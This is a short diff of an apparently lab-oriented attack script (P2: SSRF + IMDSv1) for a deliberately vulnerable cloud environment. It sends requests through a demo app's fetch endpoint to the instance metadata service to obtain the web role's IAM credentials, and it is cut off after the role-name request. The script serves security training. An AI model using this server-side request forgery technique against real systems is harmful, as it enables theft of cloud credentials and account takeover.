@@ -2,7 +2,7 @@
 # P2: SSRF + IMDSv1. Through the demo app, ask the server to fetch its own metadata service and hand
 # back the web-role credentials. Needs the lab built with: make up ENV=vuln TFARGS="-var enable_ssrf_demo=true -var my_ip=$(curl -s ifconfig.me)/32"
 . "$(dirname "$0")/lib.sh"; need_creds
-ip="$(tf web_server | grep -o '"public_ip" = "[^"]*"' | cut -d'"' -f4)"
+ip="$(tf web_public_ip)"
 base="http://$ip:8080/fetch?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/"
 info "asking the SSRF app for the instance role name"
 role="$(curl -s --max-time 8 "$base" || true)"
